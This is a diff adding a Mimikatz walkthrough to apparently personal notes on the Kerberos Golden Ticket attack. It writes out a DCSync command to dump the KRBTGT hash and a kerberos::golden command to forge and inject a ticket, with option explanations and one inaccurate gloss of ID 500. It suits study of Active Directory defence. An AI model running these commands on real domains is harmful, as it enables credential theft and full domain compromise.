@@ -12,7 +12,7 @@ Importantly, before sending a TGT, the KDC encrypts it using the password hash f
 
 # How to attack/abuse? 
 
-In a Golden Ticket attack, hackers bypass the KDC and create TGTs themselves to get access to various resources. To forge a TGT, hackers need four key pieces of information:
+**In a Golden Ticket attack, hackers bypass the KDC and create TGTs themselves to get access to various resources.** To forge a TGT, hackers need four key pieces of information:
 
 * FQDN of the domain
 * SID of the domain
@@ -23,7 +23,29 @@ In a Golden Ticket attack, hackers bypass the KDC and create TGTs themselves to 
 
 ### Here is a example attack with Mimikatz:
 
-bla
+1. Compromise the password hash for the KRBTGT account:
+
+`mimikatz.exe "lsadump::dcsync /domain:mydomain.com /user:mydomain.com\KRBTGT"`
+
+**Options: **
+lsadump::dcsync - 
+/domain — The FQDN of the domain
+/user — The KRBTGT user
+
+2. Forge Kerberos tickets:
+
+`mimikatz.exe "kerberos::golden /domain:mydomain.com /sid:S-1-5-21-5840559-2756745051-1363507867 /aes256:ffa8bd983a5a03618bdf577c2d79a467265f140ba339b89cc0a9c1bfdb4747f5 /id:500 /user:NonExistentUser /ptt"`
+
+**Options:**
+/kerberos::golden - create the golden ticket
+/domain — The FQDN of the domain
+/sid — The SID of the domain
+/aes256 — The AES-256 password hash of the KRBTGT user (alternatively, /ntlm or /rc4 can be used for NTLM hashes, and /aes128 for AES-128)
+/id - Group ID, 500 is the id from the Domain Admin
+/user — The username to be impersonated
+/ptt — Indicates that the forged ticket should be injected into the current session instead of being written to a file
+
+3. Use the forged Kerberos tickets:
 
 
 
